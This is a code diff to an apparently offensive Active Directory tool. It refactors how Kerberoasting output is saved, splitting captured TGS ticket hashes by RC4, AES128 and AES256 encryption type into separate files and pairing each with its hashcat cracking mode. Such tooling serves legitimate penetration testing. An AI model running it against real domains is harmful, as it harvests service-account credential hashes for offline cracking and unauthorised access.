@@ -84,12 +84,9 @@ def request_spns_with_asrep_roastable_users(output: str, domain: str, fqdn: str,
     if not combined_output:
         return 0
 
-    return save_hashes(
+    return save_kerberoast_hashes(
         "\n".join(combined_output),
-        r'(\$krb5tgs\$.+)$',
-        "kerberoast_hashes.txt",
-        13100,
-        "no-auth Kerberoast"
+        hash_type="no-auth Kerberoast",
     )
 
 
@@ -131,6 +128,26 @@ def save_hashes(output, pattern, filename, hashcat_mode, hash_type):
         print_status(f"[-] Failed to save hashes to {path}: {e}")
 
     return len(hashes)
+
+
+
+def save_kerberoast_hashes(output: str, hash_type: str = "Kerberoast") -> int:
+    """Split TGS hashes by encryption type and emit matching crack guidance."""
+    hash_types = (
+        (23, "kerberoast_hashes.txt", 13100, "RC4"),
+        (17, "kerberoast_aes128_hashes.txt", 19600, "AES128"),
+        (18, "kerberoast_aes256_hashes.txt", 19700, "AES256"),
+    )
+    total = 0
+    for etype, filename, mode, label in hash_types:
+        total += save_hashes(
+            output,
+            rf"(\$krb5tgs\${etype}\$.+)$",
+            filename,
+            mode,
+            f"{hash_type} {label}",
+        )
+    return total
 
 
 def try_user_file(
@@ -349,14 +366,7 @@ def kerberoasting(r: str, f: str, d: str, u: str, p: str, k: bool) -> bool:
             print_status("      Switching entire script to Kerberos authentication for second pass.")
             return True
 
-    # Auto-save Kerberoast hashes
     if output:
-        save_hashes(
-            output,
-            r'(\$krb5tgs\$.+)$',
-            "kerberoast_hashes.txt",
-            13100,
-            "Kerberoast"
-        )
+        save_kerberoast_hashes(output)
 
     return False
